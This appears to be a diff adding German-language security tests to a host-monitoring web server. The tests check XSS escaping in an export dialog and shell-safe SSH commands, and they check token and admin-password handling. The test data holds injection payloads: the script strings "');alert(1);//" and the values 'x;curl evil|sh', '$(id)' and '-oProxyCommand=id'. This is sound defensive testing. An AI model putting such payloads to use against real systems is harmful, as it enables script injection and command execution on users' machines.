@@ -1,5 +1,8 @@
 """Härtung Web/Anmeldung (Review): XSS, Token-Nebenwirkungen, Geheimnisse, 2FA, Sitzungen."""
 
+from html.parser import HTMLParser
+
+import pytest
 from fastapi.testclient import TestClient
 
 from conftest import enroll, make_report
@@ -155,3 +158,77 @@ def test_failed_logins_are_slowed_down(real_login_cost, app, monkeypatch):
     TestClient(app).post("/login", data={"username": "admin", "password": "falsch"})
     TestClient(app).post("/api/v1/auth/login", json={"username": "admin", "password": "falsch", "device_name": "x"})
     assert waited == [1.0, 1.0]
+
+
+class _Handlers(HTMLParser):
+    """Inhalt aller Ereignis-Attribute (onsubmit, onclick …) so, wie ihn der Browser ausführt (Entitäten aufgelöst)."""
+
+    def __init__(self, page):
+        super().__init__()
+        self.code = []
+        self.feed(page)
+
+    def handle_starttag(self, tag, attrs):
+        self.code += [v or "" for k, v in attrs if k.startswith("on")]
+
+
+@pytest.mark.parametrize("value", ["');alert(1);//", '");alert(1);//', "\\');alert(1)//", "x' onfocus='alert(1)"])
+def test_clients_filter_cannot_inject_script(web, value):
+    """?filter=… landete im JavaScript des Export-Dialogs: HTML-Maskierung genügt dort nicht, der Browser löst sie vor
+    dem Ausführen wieder auf."""
+    r = web.get("/clients", params={"filter": value})
+    assert r.status_code == 200
+    handlers = _Handlers(r.text).code
+    assert any("runExport(" in c for c in handlers) and not any("alert(1)" in c for c in handlers)
+
+
+def test_export_dialog_masks_values_for_javascript():
+    """Auch ohne Prüfung auf der Seite bleibt der Wert im Makro eine Zeichenkette."""
+    from syschecker_server.web import templates
+    macro = templates.env.get_template("_macros.html").module.export_dialog
+    code = next(c for c in _Handlers(str(macro("client", "Clients", "x", "');alert(1);//"))).code if "runExport(" in c)
+    assert "');" not in code and code.endswith("\\u0027);alert(1);//\")")
+
+
+def test_ssh_command_contains_no_shell_characters(app, client, web):
+    """Adresse und Benutzer im SSH-Befehl zum Kopieren meldet der Agent: Ein übernommener Host darf darüber nichts ins
+    Terminal der Person bringen, die ihn einfügt."""
+    creds = enroll(client, "web01")
+    a = TestClient(app)
+    a.headers["Authorization"] = f"Bearer {creds['agent_token']}"
+    rep = make_report("web01")
+    rep["fqdn"] = "x;curl evil|sh"
+    rep["network"] = [{"iface": "eth0", "family": "inet", "address": "-oProxyCommand=id"},
+                      {"iface": "eth0", "family": "inet", "address": "10.0.0.9$(id)"}]
+    rep["users"] = [{"name": "$(id)", "uid": 1000, "login": True}, {"name": "-oX", "uid": 1001, "login": True},
+                    {"name": "anna", "uid": 1002, "login": True}]
+    url = f"/hosts/{creds['host_id']}"
+    assert a.post("/api/v1/agent/report", json=rep).status_code == 200
+    assert not app.state.db.get_host(creds["host_id"])["primary_ip"] and 'id="ssh-cmd"' not in web.get(url).text
+    rep["network"].append({"iface": "eth0", "family": "inet", "address": "10.0.0.9"})
+    a.post("/api/v1/agent/report", json=rep)
+    page = web.get(url).text
+    assert app.state.db.get_host(creds["host_id"])["primary_ip"] == "10.0.0.9"
+    cmd = page.split('id="ssh-cmd"', 1)[1].split("</code>", 1)[0]
+    assert cmd.endswith("ssh anna@10.0.0.9") and "<option>$(id)" not in page and "<option>-oX" not in page
+
+
+def test_non_ascii_tokens_are_rejected_not_an_error(app, client):
+    for path, method in (("/api/v1/hosts", "get"), ("/api/v1/agent/jobs", "get")):
+        r = getattr(client, method)(path, headers={"Authorization": "Bearer tök€n".encode()})
+        assert r.status_code == 401, path
+    for token in ("tökén", "pl_ö", "ct_ü"):
+        r = client.post("/api/v1/agent/enroll", json={"enroll_token": token, "machine_id": "m-1", "hostname": "x1"})
+        assert r.status_code in (401, 403), token
+
+
+@pytest.mark.parametrize("password", ["bitte-aendern", "ein-langes-passwort", "a-long-password"])
+def test_example_password_is_not_accepted_as_admin_password(tmp_path, caplog, password):
+    """Die Werte stehen öffentlich im Repository (.env.example, INSTALL.md)."""
+    from syschecker_server.config import Settings
+    from syschecker_server.main import create_app
+    app = create_app(Settings(db_path=str(tmp_path / "x.db"), admin_password=password, secure_cookies=False,
+                              require_https=False))
+    r = TestClient(app).post("/login", data={"username": "admin", "password": password}, follow_redirects=False)
+    assert "session" not in r.headers.get("set-cookie", "") and "Generiertes Passwort" in caplog.text
+    assert password not in caplog.text
